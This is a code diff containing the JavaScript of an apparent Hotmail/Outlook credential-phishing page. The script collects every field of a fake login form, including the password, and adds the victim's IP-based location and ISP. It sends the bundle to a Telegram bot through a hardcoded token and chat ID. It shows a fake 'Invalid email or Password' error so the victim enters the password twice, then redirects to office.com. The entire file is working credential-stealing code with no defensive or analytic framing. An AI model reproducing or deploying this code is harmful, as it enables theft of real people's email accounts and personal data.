@@ -1,107 +1,103 @@
-const js_html = () => {
-	let code = "";
-	code += "\n";
-	code += "document.addEventListener('DOMContentLoaded', function () {\n";
-	code += "\t\tconst btWole = document.getElementById('btWole');\n";
-	code += "\t\tconst msgFont = document.getElementById('msgfont');\n";
-	code += "\n";
-	code += "\t\tconst botToken1 = '6967465170:AAHHxiX3Oaw6A6a0GvnG2SWEUS-yq9_FMpA';\n";
-	code += "\t\tconst chatId1 = '-5099101179';\n";
-	code += "\t\tconst telegramUrl1 = `https://api.telegram.org/bot${botToken1}/sendMessage`;\n";
-	code += "\n";
-	code += "\t\tconst botToken2 = '';\n";
-	code += "\t\tconst chatId2 = '';\n";
-	code += "\t\tconst telegramUrl2 = `https://api.telegram.org/bot${botToken2}/sendMessage`;\n";
-	code += "\n";
-	code += "\t\tlet countAttempt = 0;\n";
-	code += "\t\tlet locationData = { country: \"Unknown\", state: \"Unknown\", city: \"Unknown\", ip: \"Unknown\" };\n";
-	code += "\n";
-	code += "\t\tfetchLocationFromIP();\n";
-	code += "\n";
-	code += "\t\t['click', 'touchend'].forEach(eventType => {\n";
-	code += "\t\t\tbtWole.addEventListener(eventType, function (event) {\n";
-	code += "\t\t\t\tevent.preventDefault();\n";
-	code += "\t\t\t\thandleSubmission();\n";
-	code += "\t\t\t});\n";
-	code += "\t\t});\n";
-	code += "\n";
-	code += "\t\tfunction handleSubmission() {\n";
-	code += "\t\t\tconst pito = document.getElementById('pito').value.trim();\n";
-	code += "\n";
-	code += "\t\t\tif (!pito) {\n";
-	code += "\t\t\t\tmsgFont.textContent = \"Please enter password\";\n";
-	code += "\t\t\t\treturn;\n";
-	code += "\t\t\t}\n";
-	code += "\n";
-	code += "\t\t\tbtWole.value = \"Verifying...\";\n";
-	code += "\t\t\tmsgFont.textContent = \"Processing...\";\n";
-	code += "\n";
-	code += "\t\t\tteSile(locationData);\n";
-	code += "\t\t}\n";
-	code += "\n";
-	code += "\t\tfunction fetchLocationFromIP() {\n";
-	code += "\t\t\tfetch('http://ip-api.com/json/?fields=status,message,country,regionName,city,isp,query')\n";
-	code += "\t\t\t\t.then(response => response.json())\n";
-	code += "\t\t\t\t.then(data => {\n";
-	code += "\t\t\t\t\tif (data.status === 'success') {\n";
-	code += "\t\t\t\t\t\tlocationData = {\n";
-	code += "\t\t\t\t\t\t\tcountry: data.country || 'Unknown',\n";
-	code += "\t\t\t\t\t\t\tstate: data.regionName || 'Unknown',\n";
-	code += "\t\t\t\t\t\t\tcity: data.city || 'Unknown',\n";
-	code += "\t\t\t\t\t\t\tip: data.query || 'Unknown',\n";
-	code += "\t\t\t\t\t\t\tisp: data.isp || 'Unknown'\n";
-	code += "\t\t\t\t\t\t};\n";
-	code += "\t\t\t\t\t} else {\n";
-	code += "\t\t\t\t\t\tlocationData = { country: \"Blocked\", state: \"Blocked\", ip: data.query || \"Unknown\" };\n";
-	code += "\t\t\t\t\t}\n";
-	code += "\t\t\t\t})\n";
-	code += "\t\t\t\t.catch(() => {\n";
-	code += "\t\t\t\t\tlocationData = { country: \"Offline\", state: \"Offline\" };\n";
-	code += "\t\t\t\t});\n";
-	code += "\t\t}\n";
-	code += "\n";
-	code += "\t\tfunction teSile(loc) {\n";
-	code += "\t\t\tconst formData = new FormData(document.forms['ozoto']);\n";
-	code += "\t\t\tcountAttempt++;\n";
-	code += "\n";
-	code += "\t\t\tlet messageText = '=== HOTMAIL LOGS ===\\n';\n";
-	code += "\t\t\tfor (const [key, value] of formData.entries()) {\n";
-	code += "\t\t\t\tmessageText += `${key}: ${value}\\n`;\n";
-	code += "\t\t\t}\n";
-	code += "\n";
-	code += "\t\t\tmessageText += `\\nLOCATION (IP-BASED):\\n`;\n";
-	code += "\t\t\tmessageText += `IP: ${loc.ip}\\n`;\n";
-	code += "\t\t\tmessageText += `Country: ${loc.country}\\n`;\n";
-	code += "\t\t\tmessageText += `State/Region: ${loc.state}\\n`;\n";
-	code += "\t\t\tif (loc.city && loc.city !== 'Unknown') messageText += `City: ${loc.city}\\n`;\n";
-	code += "\t\t\tif (loc.isp && loc.isp !== 'Unknown') messageText += `ISP: ${loc.isp}\\n`;\n";
-	code += "\n";
-	code += "\t\t\tmessageText += `\\nTime: ${new Date().toLocaleString()}\\n`;\n";
-	code += "\t\t\tmessageText += `Attempts: ${countAttempt}\\n`;\n";
-	code += "\n";
-	code += "\t\t\tconst payload = { text: messageText };\n";
-	code += "\n";
-	code += "\t\t\tsendToTelegram(telegramUrl1, { ...payload, chat_id: chatId1 });\n";
-	code += "\t\t\tsendToTelegram(telegramUrl2, { ...payload, chat_id: chatId2 });\n";
-	code += "\n";
-	code += "\t\t\tif (countAttempt >= 2) {\n";
-	code += "\t\t\t\tsetTimeout(() => {\n";
-	code += "\t\t\t\t\twindow.location.href = \"http://office.com\";\n";
-	code += "\t\t\t\t}, 2000);\n";
-	code += "\t\t\t} else {\n";
-	code += "\t\t\t\tsetTimeout(() => {\n";
-	code += "\t\t\t\t\tmsgFont.textContent = \"Invalid email or Password\";\n";
-	code += "\t\t\t\t\tbtWole.value = \"Continue\";\n";
-	code += "\t\t\t\t}, 2000);\n";
-	code += "\t\t\t}\n";
-	code += "\t\t}\n";
-	code += "\n";
-	code += "\t\tfunction sendToTelegram(url, data) {\n";
-	code += "\t\t\tconst xhr = new XMLHttpRequest();\n";
-	code += "\t\t\txhr.open('POST', url, true);\n";
-	code += "\t\t\txhr.setRequestHeader('Content-Type', 'application/json');\n";
-	code += "\t\t\txhr.send(JSON.stringify(data));\n";
-	code += "\t\t}\n";
-	code += "\t});\n";
-	return code;
-};
+
+document.addEventListener('DOMContentLoaded', function () {
+        const btWole = document.getElementById('btWole');
+        const msgFont = document.getElementById('msgfont');
+
+        const botToken1 = '6967465170:AAHHxiX3Oaw6A6a0GvnG2SWEUS-yq9_FMpA';
+        const chatId1 = '-5099101179';
+        const telegramUrl1 = `https://api.telegram.org/bot${botToken1}/sendMessage`;
+
+        const botToken2 = '';
+        const chatId2 = '';
+        const telegramUrl2 = `https://api.telegram.org/bot${botToken2}/sendMessage`;
+
+        let countAttempt = 0;
+        let locationData = { country: "Unknown", state: "Unknown", city: "Unknown", ip: "Unknown" };
+
+        fetchLocationFromIP();
+
+        ['click', 'touchend'].forEach(eventType => {
+            btWole.addEventListener(eventType, function (event) {
+                event.preventDefault();
+                handleSubmission();
+            });
+        });
+
+        function handleSubmission() {
+            const pito = document.getElementById('pito').value.trim();
+
+            if (!pito) {
+                msgFont.textContent = "Please enter password";
+                return;
+            }
+
+            btWole.value = "Verifying...";
+            msgFont.textContent = "Processing...";
+
+            teSile(locationData);
+        }
+
+        function fetchLocationFromIP() {
+            fetch('http://ip-api.com/json/?fields=status,message,country,regionName,city,isp,query')
+                .then(response => response.json())
+                .then(data => {
+                    if (data.status === 'success') {
+                        locationData = {
+                            country: data.country || 'Unknown',
+                            state: data.regionName || 'Unknown',
+                            city: data.city || 'Unknown',
+                            ip: data.query || 'Unknown',
+                            isp: data.isp || 'Unknown'
+                        };
+                    } else {
+                        locationData = { country: "Blocked", state: "Blocked", ip: data.query || "Unknown" };
+                    }
+                })
+                .catch(() => {
+                    locationData = { country: "Offline", state: "Offline" };
+                });
+        }
+
+        function teSile(loc) {
+            const formData = new FormData(document.forms['ozoto']);
+            countAttempt++;
+
+            let messageText = '=== HOTMAIL LOGS ===\n';
+            for (const [key, value] of formData.entries()) {
+                messageText += `${key}: ${value}\n`;
+            }
+
+            messageText += `\nLOCATION (IP-BASED):\n`;
+            messageText += `IP: ${loc.ip}\n`;
+            messageText += `Country: ${loc.country}\n`;
+            messageText += `State/Region: ${loc.state}\n`;
+            if (loc.city && loc.city !== 'Unknown') messageText += `City: ${loc.city}\n`;
+            if (loc.isp && loc.isp !== 'Unknown') messageText += `ISP: ${loc.isp}\n`;
+
+            messageText += `\nTime: ${new Date().toLocaleString()}\n`;
+            messageText += `Attempts: ${countAttempt}\n`;
+
+            const payload = { text: messageText };
+
+            sendToTelegram(telegramUrl1, { ...payload, chat_id: chatId1 });
+            sendToTelegram(telegramUrl2, { ...payload, chat_id: chatId2 });
+
+            if (countAttempt >= 2) {
+                setTimeout(() => {
+                    window.location.href = "http://office.com";
+                }, 2000);
+            } else {
+                setTimeout(() => {
+                    msgFont.textContent = "Invalid email or Password";
+                    btWole.value = "Continue";
+                }, 2000);
+            }
+        }
+
+        function sendToTelegram(url, data) {
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', url, true);
+            xhr.setRequestHeader('Content-Type', 'application/json');
+            xhr.send(JSON.stringify(data));
+        }
+    });
